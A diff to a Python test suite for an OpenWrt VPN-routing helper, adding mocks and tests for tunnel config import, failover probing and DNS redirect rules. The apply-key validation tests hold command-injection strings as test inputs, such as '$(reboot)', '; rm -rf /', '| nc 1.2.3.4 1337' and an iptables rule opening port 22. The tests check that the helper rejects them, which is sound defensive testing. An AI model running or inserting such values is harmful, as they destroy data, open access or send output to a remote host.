@@ -8,7 +8,9 @@ import json
 import os
 from pathlib import Path
 import subprocess
+import shutil
 import tempfile
+import time
 import unittest
 import zoneinfo
 
@@ -16,7 +18,7 @@ MAC = "aa:bb:cc:dd:ee:ff"
 ROOT = Path(__file__).resolve().parents[1]
 WORK = None
 MOCK = r'''#!/usr/bin/env python3
-import datetime,json,os,sys,time,zoneinfo
+import datetime,json,os,re,sys,time,zoneinfo
 from pathlib import Path
 root=Path(os.environ['FIXTURE_ROOT']); name=Path(sys.argv[0]).name; args=sys.argv[1:]
 if name == 'date':
@@ -41,13 +43,40 @@ if name == 'date':
 with (root/'commands.jsonl').open('a') as log: log.write(json.dumps([name,args])+'\n')
 if name == 'uci':
     args=[x for x in args if x!='-q']; dbfile=root/'uci.json'; db=json.loads(dbfile.read_text())
+    def resolve_at(key):
+        m=re.fullmatch(r'([A-Za-z0-9_-]+)\.@([A-Za-z0-9_-]+)\[(\d+)\](?:\.(.+))?', key)
+        if not m: return key
+        config,typ,idx,opt=m.group(1),m.group(2),int(m.group(3)),m.group(4)
+        ids=[]; prefix=config+'.'
+        for k,v in db.items():
+            if not str(k).startswith(prefix): continue
+            rest=k[len(prefix):]
+            if '.' in rest or v!=typ: continue
+            ids.append(rest)
+        if idx>=len(ids): return None
+        base=prefix+ids[idx]
+        return base+'.'+opt if opt else base
+    def store_key(key):
+        if key in db: return key
+        alt=resolve_at(key)
+        return alt or key
     if args[0]=='get':
-        if args[1] not in db: sys.exit(1)
-        val=db[args[1]]
+        key=args[1]
+        if key not in db:
+            alt=resolve_at(key)
+            if not alt or alt not in db: sys.exit(1)
+            key=alt
+        val=db[key]
         if isinstance(val,list): print(' '.join(str(x) for x in val))
         else: print(val)
     elif args[0]=='set':
-        key,val=args[1].split('=',1); db[key]=val; dbfile.write_text(json.dumps(db))
+        key,val=args[1].split('=',1); db[store_key(key)]=val; dbfile.write_text(json.dumps(db))
+    elif args[0]=='add':
+        config,typ=args[1],args[2]; n=0
+        while f'{config}.cfg{n:02d}' in db: n+=1
+        sid=f'cfg{n:02d}'; db[f'{config}.{sid}']=typ; dbfile.write_text(json.dumps(db)); print(sid)
+    elif args[0]=='commit':
+        sys.exit(0)
     elif args[0]=='add_list':
         key,val=args[1].split('=',1)
         cur=db.get(key)
@@ -55,7 +84,13 @@ if name == 'uci':
         elif cur is not None: db[key]=[cur,val]
         else: db[key]=[val]
         dbfile.write_text(json.dumps(db))
-    elif args[0]=='delete': db.pop(args[1],None); dbfile.write_text(json.dumps(db))
+    elif args[0]=='delete':
+        key=store_key(args[1])
+        if '.' in key and key in db and '.' not in key.split('.',1)[1]:
+            for k in [k for k in list(db) if k==key or k.startswith(key+'.')]: db.pop(k,None)
+        else:
+            db.pop(key,None)
+        dbfile.write_text(json.dumps(db))
     elif args[0]=='export': print(json.dumps(db))
     elif args[0]=='show':
         prefix=(args[1]+'.') if len(args)>1 else ''
@@ -65,6 +100,13 @@ if name == 'uci':
                     for item in v: print(f"{k}='{item}'")
                 else:
                     print(f"{k}='{v}'")
+elif name=='fw4':
+    if os.environ.get('FW4_FAIL'):
+        sys.stderr.write('fw4 reload failed\n'); sys.exit(1)
+    if args and args[0]=='reload':
+        nft=root/'nftables'/'34-pilot-dns53.nft'
+        (root/'fw4-dns53-present').write_text('1\n' if nft.exists() else '0\n')
+    sys.exit(0)
 elif name=='ifstatus':
     f=root/'ifstatus.json'
     if f.exists():
@@ -76,6 +118,12 @@ elif name=='ping':
     delay=float(os.environ.get('PING_SLEEP') or 0)
     if delay: time.sleep(delay)
     target=args[-1] if args else ''
+    once=set(filter(None, os.environ.get('PING_FAIL_ONCE','').split()))
+    if target in once:
+        stamp=root/('ping-failed-once-'+target.replace(':','-'))
+        if not stamp.exists():
+            stamp.write_text('1')
+            sys.exit(1)
     ok_targets=set(os.environ.get('PING_OK','').split())
     if target in ok_targets:
         print(f'64 bytes from {target}: seq=0 ttl=56 time=12.3 ms')
@@ -114,7 +162,16 @@ elif name=='ifup':
     iface=args[0] if args else ''
     if iface: (root/'sys-net'/iface).mkdir(parents=True, exist_ok=True)
     sys.exit(0)
+elif name=='ifdown':
+    if os.environ.get('IFDOWN_FAIL'):
+        sys.stderr.write('ifdown failed\\n'); sys.exit(1)
+    iface=args[0] if args else ''
+    sys.exit(0)
 elif name=='ip':
+    if 'get' in args:
+        dev = os.environ.get('IP_ROUTE_GET_DEV', 'eth0')
+        print(f"{args[-1]} dev {dev} src 192.168.1.100")
+        sys.exit(0)
     if 'route' in args and 'show' in args:
         if os.environ.get('NO_DEFAULT_ROUTE') or (root/'no_default_route').exists():
             sys.exit(0)
@@ -155,6 +212,28 @@ elif name=='sysupgrade':
         (root/'backup_mode.txt').write_text(oct(mode))
         tar_path.write_bytes(b'dummy-backup-archive-content')
         sys.exit(0)
+elif name=='iwinfo':
+    if 'phyname' in args:
+        print('phy0')
+        sys.exit(0)
+elif name=='iw':
+    if 'station' in args and 'dump' in args:
+        sta_file = root / 'iw_station_dump.txt'
+        if sta_file.exists():
+            sys.stdout.write(sta_file.read_text())
+        else:
+            print("Station aa:bb:cc:dd:ee:ff (on phy0-ap0)\n\trx bytes: 1000\n\ttx bytes: 2000")
+    elif 'survey' in args and 'dump' in args:
+        print("frequency: 5180 MHz [in use]\nnoise: -95 dBm\nchannel active time: 1000 ms\nchannel busy time: 100 ms\nchannel receive time: 50 ms\nchannel transmit time: 50 ms")
+    elif 'info' in args:
+        print("\tchannel 36 (5180 MHz), width: 20 MHz, center1: 5180 MHz")
+    elif 'phy' in args and 'channels' in args:
+        print("* 5180 MHz [36] (20.0 dBm)\n  Maximum TX power: 20.0 dBm\n  Channel widths: 20MHz 40MHz 80MHz 160MHz")
+    elif 'reg' in args and 'get' in args:
+        print("global\ncountry RU: DFS-UNSET")
+    elif 'scan' in args and 'dump' in args:
+        print("BSS 00:11:22:33:44:55(on phy0-ap0)\n\tfreq: 5180\n\tsignal: -60 dBm\n\tlast seen: 120 ms ago\n\tSSID: NeighborWiFi\n\t* primary channel: 36")
+    sys.exit(0)
 '''
 
 
@@ -166,15 +245,22 @@ class HelperTests(unittest.TestCase):
         self.router = self.root/'vpnsplit'
         (self.router/'secrets').mkdir(parents=True)
         self.bin = self.root/'bin'; self.bin.mkdir()
-        for name in ('uci','nft','ip','ifup','ifdown','sleep','awg','logger','date','sysupgrade','ifstatus','ping','pidof','ps'):
+        for name in ('uci','nft','ip','ifup','ifdown','sleep','awg','logger','date','sysupgrade','ifstatus','ping','pidof','ps','iw','fw4','iwinfo'):
             path=self.bin/name; path.write_text(MOCK); path.chmod(0o755)
         (self.root/'TZ').write_text('UTC0\n')
         (self.root/'uci.json').write_text('{}')
+        (self.root/'proc').mkdir(parents=True, exist_ok=True)
+        (self.root/'proc'/'uptime').write_text('1000.00 2000.00\n')
+        (self.root/'dnsmasq.d').mkdir(parents=True, exist_ok=True)
+        (self.root/'config').mkdir(parents=True, exist_ok=True)
+        (self.root/'sys-net').mkdir(parents=True, exist_ok=True)
+        (self.root/'sys-net'/'phy0-ap0').mkdir(parents=True, exist_ok=True)
+        (self.root/'backups').mkdir(parents=True, exist_ok=True)
         self.routes=self.router/'tunnel-routes.sh'
         self.routes.write_text("#!/bin/sh\nPRIMARY_EP=192.0.2.10\nBACKUP_EP=192.0.2.11\n")
         self.routes.chmod(0o755)
         services=self.root/'services'; services.mkdir()
-        for name in ('cron','system','vpnfailover','dnsmasq'):
+        for name in ('cron','system','dnsmasq','network'):
             p=services/name
             if name == 'cron':
                 p.write_text(f'#!/bin/sh\ntouch "{self.root / "crond-restarted"}"\nexit 0\n')
@@ -188,7 +274,9 @@ class HelperTests(unittest.TestCase):
                       '/usr/share/nftables.d':str(self.root/'nftshare'),'/etc/crontabs/root':str(self.root/'cron'),
                       '/etc/init.d':str(services),'/etc/TZ':str(self.root/'TZ'),'/tmp/TZ':str(self.root/'TZ'),
                       '/tmp/pilot':str(self.root/'pilot'),'/tmp/vpnsplit.active':str(self.root/'active'),
-                      '/sys/class/net':str(self.root/'sys-net'),'/etc/hotplug.d':str(self.root/'hotplug')}
+                      '/sys/class/net':str(self.root/'sys-net'),'/etc/hotplug.d':str(self.root/'hotplug'),
+                      '/etc/dnsmasq.d':str(self.root/'dnsmasq.d'),'/etc/config':str(self.root/'config'),
+                      '/proc/uptime':str(self.root/'proc'/'uptime')}
         for before,after in replacements.items(): helper=helper.replace(before,after)
         self.helper=self.root/'helper.sh'; self.helper.write_text(helper)
         self.env=dict(os.environ,PATH=str(self.bin)+os.pathsep+os.environ['PATH'],FIXTURE_ROOT=str(self.root))
@@ -499,10 +587,28 @@ class HelperTests(unittest.TestCase):
         self.assertIn('ip rule still present', kept.stderr)
         self.assertIn('192.0.2.50', f.read_text())
 
-    def test_watchdog_init_refusal_is_not_success(self):
-        (self.root/'services'/'vpnfailover').write_text('#!/bin/sh\nexit 1\n')
-        result=self.run_helper('set-watchdog','on',ok=False)
-        self.assert_no_success(result)
+    def test_watchdog_commands_removed(self):
+        for cmd in ('set-watchdog', 'restart-watchdog', 'set-watchdog-params'):
+            result = self.run_helper(cmd, 'on', ok=False)
+            self.assertNotIn('watchdog=', result.stdout)
+
+    def test_probe_failover_to_provider_when_all_tunnels_stop(self):
+        # Issue #15: In auto mode, when all tunnels are inactive or fail probe,
+        # probe automatically fails over to provider (direct).
+        self.write_wan_ifstatus(up=True, l3_device='eth1', address='100.64.0.10', nexthop='100.64.0.1', dns=['195.208.4.1'])
+        (self.root / 'sys-net' / 'awg0').mkdir(parents=True, exist_ok=True)
+        db = json.loads((self.root / 'uci.json').read_text())
+        db['network.awg0.proto'] = 'amneziawg'
+        db['network.awg0.dns'] = '198.51.100.10'
+        (self.root / 'uci.json').write_text(json.dumps(db))
+        (self.bin / 'awg').write_text('#!/bin/sh\necho "peer 0"\n')
+        (self.bin / 'awg').chmod(0o755)
+        (self.root / 'active').write_text('awg0\n')
+        (self.router / 'force').unlink(missing_ok=True)
+        # Tunnels do not answer (only WAN answers)
+        self.env['PING_OK'] = '100.64.0.1 195.208.4.1'
+        self.run_helper('probe')
+        self.assertEqual((self.root / 'active').read_text().strip(), 'direct')
 
     def test_ifup_nonzero_is_not_success(self):
         self.env['IFUP_FAIL']='1'
@@ -581,6 +687,125 @@ class HelperTests(unittest.TestCase):
         p4.write_text('PrivateKey = aGVsbG9wcml2YXRla2V5MTIzNDU2Nzg5MDEyMzQ1Njc4OTAxMjM=\nPublicKey = aGVsbG9wdWJsaWNrZXkxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMzQ=\nAddress = 10.0.0.2/32\nJc = $(reboot)\nEndpoint = vpn.example:443\n')
         self.run_helper('apply-key', 'awg0', str(p4), ok=False)
         self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
+
+        p5 = self.config(extra='PostUp = iptables -I INPUT -p tcp --dport 22 -j ACCEPT\n')
+        res5 = self.run_helper('apply-key', 'awg0', str(p5), ok=False)
+        self.assertIn("forbidden command directive: PostUp", res5.stderr)
+        self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
+
+        p6 = self.config(extra='pre_down = /bin/sh -c reboot\n')
+        res6 = self.run_helper('apply-key', 'awg0', str(p6), ok=False)
+        self.assertIn("forbidden command directive: pre_down", res6.stderr)
+        self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
+
+        p7 = self.config(extra='# $(reboot)\n')
+        self.run_helper('apply-key', 'awg0', str(p7), ok=False)
+        self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
+
+        # Single I1 test verifying rejection is strictly from ';' / invalid format
+        p_i1 = self.router / 'secrets' / 'single_i1_cmd.conf'
+        p_i1.write_text(
+            "PrivateKey = aGVsbG9wcml2YXRla2V5MTIzNDU2Nzg5MDEyMzQ1Njc4OTAxMjM=\n"
+            "PublicKey = aGVsbG9wdWJsaWNrZXkxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMzQ=\n"
+            "Address = 10.0.0.2/32\n"
+            "Jc = 4\n"
+            "Endpoint = vpn.example:443\n"
+            "I1 = <r 2>; iptables -F\n"
+        )
+        res_i1 = self.run_helper('apply-key', 'awg0', str(p_i1), ok=False)
+        self.assertIn("invalid format for I1", res_i1.stderr)
+        self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
+
+        # Single I2–I5 tests verifying each init packet format is validated and commands are rejected
+        for idx, evil_val in enumerate([
+            "<rd 4> && reboot",
+            "<rc 8> | nc 1.2.3.4 1337",
+            "<t>; rm -rf /",
+            "<b 0x1234> ; uci set firewall.test=1",
+        ], start=2):
+            p_i = self.router / 'secrets' / f'single_i{idx}_cmd.conf'
+            p_i.write_text(
+                "PrivateKey = aGVsbG9wcml2YXRla2V5MTIzNDU2Nzg5MDEyMzQ1Njc4OTAxMjM=\n"
+                "PublicKey = aGVsbG9wdWJsaWNrZXkxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMzQ=\n"
+                "Address = 10.0.0.2/32\n"
+                "Jc = 4\n"
+                "Endpoint = vpn.example:443\n"
+                f"I{idx} = {evil_val}\n"
+            )
+            res_i = self.run_helper('apply-key', 'awg0', str(p_i), ok=False)
+            self.assertIn(f"invalid format for I{idx}", res_i.stderr)
+            self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
+
+        p9 = self.config(extra='I1 = <r 2>$(reboot)\n')
+        self.run_helper('apply-key', 'awg0', str(p9), ok=False)
+        self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
+
+        # Keys with benign prefixes (e.g. ScriptTimeout, CommandOption, PostUpdate) must NOT be rejected
+        p_benign = self.router / 'secrets' / 'benign_directive_prefixes.conf'
+        p_benign.write_text(
+            "PrivateKey = aGVsbG9wcml2YXRla2V5MTIzNDU2Nzg5MDEyMzQ1Njc4OTAxMjM=\n"
+            "PublicKey = aGVsbG9wdWJsaWNrZXkxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMzQ=\n"
+            "Address = 10.0.0.2/32\n"
+            "Jc = 4\n"
+            "Endpoint = vpn.example:443\n"
+            "ScriptTimeout = 30\n"
+            "CommandOption = fast\n"
+            "PostUpdate = off\n"
+        )
+        res_benign = self.run_helper('apply-key', 'awg0', str(p_benign))
+        self.assertIn('address=10.0.0.2/32', res_benign.stdout)
+
+    def test_amnezia_wg_2_random_bytes_init_packet_accepted(self):
+        awg2_conf = (
+            "[Interface]\n"
+            "PrivateKey = aGVsbG9wcml2YXRla2V5MTIzNDU2Nzg5MDEyMzQ1Njc4OTAxMjM=\n"
+            "Address = 100.101.219.172/32\n"
+            "Jc = 5\n"
+            "Jmin = 10\n"
+            "Jmax = 80\n"
+            "S1 = 1131\n"
+            "S2 = 1018\n"
+            "S3 = 943\n"
+            "S4 = 12\n"
+            "H1 = 1\n"
+            "H2 = 2\n"
+            "H3 = 3\n"
+            "H4 = 4\n"
+            "HeaderProtectionKey = aGVsbG9oZWFkZXJwcm90ZWN0aW9ua2V5MTIzNDU2Nzg=\n"
+            "RekeyAfterTime = 100-120\n"
+            "RekeyTimeout = 3-8\n"
+            "RejectAfterTime = 150-180\n"
+            "KeepaliveTimeout = 7-13\n"
+            "MaxHandshakeAttempts = 15-20\n"
+            "ContentPaddingAddition = 10-100\n"
+            "I1 = <r 2><b 0x818000010001000000000354526b044d61696c0272550000010001c00c000100010000001e00045fa32938>\n"
+            "I2 = <rd 4>\n"
+            "I3 = <rc 8>\n"
+            "I4 = <t>\n"
+            "I5 = <b 0xabcd>\n"
+            "\n"
+            "[Peer]\n"
+            "PublicKey = aGVsbG9wdWJsaWNrZXkxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMzQ=\n"
+            "PresharedKey = aGVsbG9wcmVzaGFyZWRrZXkxMjM0NTY3ODkwMTIzNDU2Nzg=\n"
+            "Endpoint = 153.76.213.249:1961\n"
+            "AllowedIPs = 0.0.0.0/0, ::/0\n"
+            "PersistentKeepalive = 25-35\n"
+        )
+        p = self.router / 'secrets' / 'awg2.conf'
+        p.write_text(awg2_conf)
+        res = self.run_helper('apply-key', 'awg0', str(p))
+        self.assertIn('address=100.101.219.172/32', res.stdout)
+        data = json.loads((self.root / 'uci.json').read_text())
+        self.assertEqual(data.get('network.awg0.awg_jc'), '5')
+        self.assertEqual(data.get('network.awg0.awg_s3'), '943')
+        self.assertEqual(data.get('network.awg0.awg_s4'), '12')
+        self.assertEqual(data.get('network.awg0.awg_i1'), '<r 2><b 0x818000010001000000000354526b044d61696c0272550000010001c00c000100010000001e00045fa32938>')
+        self.assertEqual(data.get('network.awg0.awg_i2'), '<rd 4>')
+        self.assertEqual(data.get('network.awg0.awg_i3'), '<rc 8>')
+        self.assertEqual(data.get('network.awg0.awg_i4'), '<t>')
+        self.assertEqual(data.get('network.awg0.awg_i5'), '<b 0xabcd>')
+        self.assertEqual(data.get('network.awg0.awg_rekey_after_time'), '100-120')
+        self.assertEqual(data.get('network.awg0_peer.persistent_keepalive'), '25-35')
 
     def test_real_amnezia_wg_config_accepted(self):
         real_conf = (
@@ -875,7 +1100,8 @@ class HelperTests(unittest.TestCase):
         self.assertNotIn('8.8.8.8', targets)
         self.assertNotIn('9.9.9.9', targets)
         external = [t for t in targets if t != '100.64.0.1']
-        self.assertEqual(external, dns[:4])
+        # Each unanswered target is tried twice; one loss is not "down".
+        self.assertEqual(external, [ip for ip in dns[:4] for _ in (0, 1)])
 
     def test_busy_probe_lock_does_not_record_wan_down(self):
         self.write_wan_ifstatus(up=True, l3_device='eth1', address='100.64.0.10', nexthop='100.64.0.1', dns=['195.208.4.1'])
@@ -1116,6 +1342,22 @@ class HelperTests(unittest.TestCase):
         self.assertIn('ok', del_ok.stdout)
         self.assertFalse(not_in_use_conf.exists())
 
+        # 8. apply-key for dynamic tunnel wg0 succeeds and records WG0_EP in routes
+        wg_apply_conf = self.router / 'secrets' / 'wg-apply.conf'
+        wg_apply_conf.write_text(
+            f'PrivateKey = {priv_key}\n'
+            f'PublicKey = {pub_key}\n'
+            'Address = 10.10.0.5/32\n'
+            'Endpoint = wg2.example.com:51820\n'
+            'Jc = 4\n'
+        )
+        self.run_helper('apply-key', 'wg0', str(wg_apply_conf))
+        self.assertIn("WG0_EP='wg2.example.com'", self.routes.read_text())
+
+        # 9. apply-key rejects invalid tunnel name
+        res_bad_if = self.run_helper('apply-key', 'bad/name;echo', str(wg_apply_conf), ok=False)
+        self.assertIn('bad interface name', res_bad_if.stderr)
+
     def test_hyphenated_tunnel_names_accepted_in_helper(self):
         self.env['TEST_FULL'] = '1'
         self.env['PS_OUTPUT'] = '/bin/sh /etc/vpnsplit/failover.sh\n'
@@ -1208,6 +1450,188 @@ class HelperTests(unittest.TestCase):
         dns_conf2 = (self.router / 'dns.conf').read_text()
         self.assertIn('RU_DNS="195.208.4.1 195.208.5.1"\n', dns_conf2)
         self.assertIn('GLOBAL_DNS="198.51.100.99"\n', dns_conf2)
+
+    def _write_uci(self, values):
+        db = json.loads((self.root / 'uci.json').read_text())
+        db.update(values)
+        (self.root / 'uci.json').write_text(json.dumps(db))
+
+    def _hijack(self, section, enabled='1', src='lan', dest_ip=None, src_dport='53'):
+        values = {
+            f'firewall.{section}': 'redirect',
+            f'firewall.{section}.name': 'Intercept-DNS',
+            f'firewall.{section}.src': src,
+            f'firewall.{section}.proto': 'tcp udp',
+            f'firewall.{section}.src_dport': src_dport,
+            f'firewall.{section}.dest_port': '53',
+            f'firewall.{section}.target': 'DNAT',
+        }
+        if enabled is not None:
+            values[f'firewall.{section}.enabled'] = enabled
+        if dest_ip is not None:
+            values[f'firewall.{section}.dest_ip'] = dest_ip
+        return values
+
+    def _dns_flag(self, text):
+        for line in text.splitlines():
+            if line.startswith('redirect53='):
+                return line.split('=', 1)[1]
+        self.fail('dns output has no redirect53: ' + text)
+
+    def test_dns_reads_enabled_lan_hijack_not_the_conf_flag(self):
+        (self.router / 'dns.conf').write_text(
+            'RU_DNS="195.208.4.1"\nGLOBAL_DNS="198.51.100.1"\nREDIRECT53="0"\n'
+        )
+        self._write_uci(self._hijack('lan53', enabled='1'))
+        out = self.run_helper('dns').stdout
+        self.assertEqual(self._dns_flag(out), '1')
+
+    def test_dns_reads_off_when_conf_flag_is_on_but_hijack_is_disabled(self):
+        (self.router / 'dns.conf').write_text(
+            'RU_DNS="195.208.4.1"\nGLOBAL_DNS="198.51.100.1"\nREDIRECT53="1"\n'
+        )
+        self._write_uci(self._hijack('lan53', enabled='0'))
+        out = self.run_helper('dns').stdout
+        self.assertEqual(self._dns_flag(out), '0')
+
+    def test_dns_ignores_port53_forward_to_another_host(self):
+        (self.router / 'dns.conf').write_text('RU_DNS="195.208.4.1"\nGLOBAL_DNS="198.51.100.1"\n')
+        self._write_uci({
+            'network.lan.ipaddr': '192.168.1.1',
+            **self._hijack('pihole', enabled='1', dest_ip='192.168.1.50'),
+        })
+        out = self.run_helper('dns').stdout
+        self.assertEqual(self._dns_flag(out), '0')
+
+    def test_dns_counts_hijack_whose_dest_is_the_router(self):
+        (self.router / 'dns.conf').write_text('RU_DNS="195.208.4.1"\nGLOBAL_DNS="198.51.100.1"\n')
+        self._write_uci({
+            'network.lan.ipaddr': '192.168.1.1/24',
+            **self._hijack('lan53', enabled='1', dest_ip='192.168.1.1'),
+        })
+        out = self.run_helper('dns').stdout
+        self.assertEqual(self._dns_flag(out), '1')
+
+    def test_set_dns_off_disables_every_hijack_and_deletes_nft_before_reload(self):
+        nft_dir = self.root / 'nftables'
+        nft_dir.mkdir()
+        (nft_dir / '34-pilot-dns53.nft').write_text('chain pilot_dns_redirect { }\n')
+        (nft_dir / '32-rkn-lock.nft').write_text('chain rkn { }\n')
+        self._write_uci({
+            **self._hijack('lan53', enabled='1'),
+            **self._hijack('lan53b', enabled='1'),
+            **self._hijack('pihole', enabled='1', dest_ip='10.9.9.9'),
+            'network.lan.ipaddr': '192.168.1.1',
+        })
+        result = self.run_helper(
+            'set-dns',
+            stdin='ru=195.208.4.1\nglobal=198.51.100.1\nredirect53=0\n',
+        )
+        self.assertEqual(result.stdout.strip(), 'ok')
+        db = json.loads((self.root / 'uci.json').read_text())
+        self.assertEqual(db['firewall.lan53.enabled'], '0')
+        self.assertEqual(db['firewall.lan53b.enabled'], '0')
+        self.assertEqual(db['firewall.lan53.name'], 'Intercept-DNS')
+        self.assertEqual(db['firewall.pihole.enabled'], '1')
+        self.assertEqual(db['firewall.pihole.dest_ip'], '10.9.9.9')
+        self.assertFalse((nft_dir / '34-pilot-dns53.nft').exists())
+        self.assertTrue((nft_dir / '32-rkn-lock.nft').exists())
+        self.assertEqual((self.root / 'fw4-dns53-present').read_text(), '0\n')
+        self.assertIn(['reload'], self.logged_commands('fw4'))
+        self.assertNotIn('REDIRECT53=', (self.router / 'dns.conf').read_text())
+
+    def test_set_dns_on_enables_existing_hijack_without_a_new_nft_file(self):
+        nft_dir = self.root / 'nftables'
+        nft_dir.mkdir()
+        (nft_dir / '34-pilot-dns53.nft').write_text('chain pilot_dns_redirect { }\n')
+        self._write_uci(self._hijack('custom', enabled='0'))
+        result = self.run_helper(
+            'set-dns',
+            stdin='ru=195.208.4.1\nglobal=198.51.100.1\nredirect53=1\n',
+        )
+        self.assertEqual(result.stdout.strip(), 'ok')
+        db = json.loads((self.root / 'uci.json').read_text())
+        self.assertEqual(db['firewall.custom.enabled'], '1')
+        self.assertEqual(db['firewall.custom.name'], 'Intercept-DNS')
+        self.assertNotIn('firewall.dnshijack', db)
+        self.assertFalse((nft_dir / '34-pilot-dns53.nft').exists())
+        self.assertEqual((self.root / 'fw4-dns53-present').read_text(), '0\n')
+        out = self.run_helper('dns').stdout
+        self.assertEqual(self._dns_flag(out), '1')
+
+    def test_set_dns_on_creates_ipv4_and_ipv6_sections_when_none_exist(self):
+        (self.root / 'nftables').mkdir()
+        result = self.run_helper(
+            'set-dns',
+            stdin='ru=195.208.4.1\nglobal=198.51.100.1\nredirect53=1\n',
+        )
+        self.assertEqual(result.stdout.strip(), 'ok')
+        db = json.loads((self.root / 'uci.json').read_text())
+        for section, family in (('dnshijack', 'ipv4'), ('dnshijack6', 'ipv6')):
+            self.assertEqual(db[f'firewall.{section}'], 'redirect')
+            self.assertEqual(db[f'firewall.{section}.src'], 'lan')
+            self.assertEqual(db[f'firewall.{section}.src_dport'], '53')
+            self.assertEqual(db[f'firewall.{section}.dest_port'], '53')
+            self.assertEqual(db[f'firewall.{section}.target'], 'DNAT')
+            self.assertEqual(db[f'firewall.{section}.family'], family)
+            self.assertEqual(db[f'firewall.{section}.enabled'], '1')
+            self.assertNotIn(f'firewall.{section}.dest_ip', db)
+        self.assertIn(db['firewall.dnshijack.name'], ('Intercept-DNS', 'Intercept-DNS6'))
+        self.assertFalse((self.root / 'nftables' / '34-pilot-dns53.nft').exists())
+        self.assertIn(['reload'], self.logged_commands('fw4'))
+
+    def test_set_dns_on_does_not_overwrite_a_taken_dnshijack_name(self):
+        self._write_uci({
+            'network.lan.ipaddr': '192.168.1.1',
+            **self._hijack('dnshijack', enabled='1', dest_ip='192.168.1.50'),
+            'firewall.dnshijack6': 'rule',
+            'firewall.dnshijack6.name': 'keep-me',
+        })
+        result = self.run_helper(
+            'set-dns',
+            stdin='ru=195.208.4.1\nglobal=198.51.100.1\nredirect53=1\n',
+        )
+        self.assertEqual(result.stdout.strip(), 'ok')
+        db = json.loads((self.root / 'uci.json').read_text())
+        self.assertEqual(db['firewall.dnshijack.dest_ip'], '192.168.1.50')
+        self.assertEqual(db['firewall.dnshijack.enabled'], '1')
+        self.assertEqual(db['firewall.dnshijack6'], 'rule')
+        self.assertEqual(db['firewall.dnshijack6.name'], 'keep-me')
+        created = [
+            key for key, value in db.items()
+            if key.startswith('firewall.cfg') and '.' not in key[len('firewall.'):] and value == 'redirect'
+        ]
+        self.assertGreaterEqual(len(created), 2)
+        for key in created:
+            self.assertEqual(db[f'{key}.src'], 'lan')
+            self.assertEqual(db[f'{key}.family'] in ('ipv4', 'ipv6'), True)
+            self.assertNotIn(f'{key}.dest_ip', db)
+
+    def test_set_dns_without_redirect_leaves_firewall_and_nft_file(self):
+        nft_dir = self.root / 'nftables'
+        nft_dir.mkdir()
+        (nft_dir / '34-pilot-dns53.nft').write_text('chain pilot_dns_redirect { }\n')
+        self._write_uci(self._hijack('lan53', enabled='0'))
+        self.write_wan_ifstatus(
+            up=True, l3_device='pppoe-wan', address='100.64.0.10',
+            nexthop='100.64.0.1', dns=['195.208.4.1'],
+        )
+        result = self.run_helper('set-dns', stdin='global=198.51.100.1\n')
+        self.assertEqual(result.stdout.strip(), 'ok')
+        db = json.loads((self.root / 'uci.json').read_text())
+        self.assertEqual(db['firewall.lan53.enabled'], '0')
+        self.assertTrue((nft_dir / '34-pilot-dns53.nft').exists())
+        self.assertEqual(self.logged_commands('fw4'), [])
+
+    def test_set_dns_reports_failure_when_fw4_reload_fails(self):
+        self.env['FW4_FAIL'] = '1'
+        result = self.run_helper(
+            'set-dns',
+            stdin='ru=195.208.4.1\nglobal=198.51.100.1\nredirect53=1\n',
+            ok=False,
+        )
+        self.assertIn('fw4 reload failed', result.stderr)
+        self.assertNotEqual(result.stdout.strip(), 'ok')
 
     def _same_device_http(self, url, ip):
         helper = self.helper.read_text()
@@ -1314,6 +1738,1231 @@ class HelperTests(unittest.TestCase):
             self.assertNotIn('setBypass(d, on: !on)', text)
             self.assertNotIn('VPN', text)
 
+    def test_iface_list_json_output(self):
+        (self.root / 'sys-net' / 'br-lan' / 'statistics').mkdir(parents=True, exist_ok=True)
+        (self.root / 'sys-net' / 'br-lan' / 'statistics' / 'rx_bytes').write_text('1048576\n')
+        (self.root / 'sys-net' / 'br-lan' / 'statistics' / 'tx_bytes').write_text('524288\n')
+        uci_config = {
+            "network.loopback": "interface",
+            "network.loopback.proto": "static",
+            "network.loopback.ipaddr": "127.0.0.1",
+            "network.loopback.netmask": "255.0.0.0",
+            "network.loopback.device": "lo",
+            "network.lan": "interface",
+            "network.lan.proto": "static",
+            "network.lan.ipaddr": "192.168.1.1",
+            "network.lan.netmask": "255.255.255.0",
+            "network.lan.device": "br-lan",
+            "network.wan": "interface",
+            "network.wan.proto": "dhcp",
+            "network.wan.device": "eth0",
+            "firewall.@zone[0].name": "lan",
+            "firewall.@zone[0].network": ["lan"],
+            "firewall.@zone[1].name": "wan",
+            "firewall.@zone[1].network": ["wan"]
+        }
+        (self.root / 'uci.json').write_text(json.dumps(uci_config))
+        result = self.run_helper('iface-list')
+        data = json.loads(result.stdout)
+        self.assertIsInstance(data, list)
+        by_name = {item['name']: item for item in data}
+        self.assertIn('loopback', by_name)
+        self.assertIn('lan', by_name)
+        self.assertIn('wan', by_name)
+
+        wan = by_name['wan']
+        self.assertEqual(wan['proto'], 'dhcp')
+        self.assertEqual(wan['zone'], 'wan')
+        self.assertFalse(wan['isVPN'])
+        self.assertTrue(wan['protection']['isDefaultGateway'])
+        self.assertFalse(wan['protection']['canDelete'])
+        self.assertTrue(wan['protection']['canDown'])
+        self.assertIn('default_gateway', wan['protection']['reasons'])
+
+        lan = by_name['lan']
+        self.assertEqual(lan['proto'], 'static')
+        self.assertEqual(lan['ipAddress'], '192.168.1.1')
+        self.assertEqual(lan['netmask'], '255.255.255.0')
+        self.assertEqual(lan['zone'], 'lan')
+        self.assertEqual(lan['rxBytes'], 1048576)
+        self.assertEqual(lan['txBytes'], 524288)
+        self.assertTrue(lan['protection']['isSystemCore'])
+        self.assertFalse(lan['protection']['canDelete'])
+        self.assertIn('system_core', lan['protection']['reasons'])
+
+        loopback = by_name['loopback']
+        self.assertEqual(loopback['proto'], 'static')
+        self.assertTrue(loopback['protection']['isSystemCore'])
+        self.assertFalse(loopback['protection']['canDown'])
+        self.assertFalse(loopback['protection']['canDelete'])
+
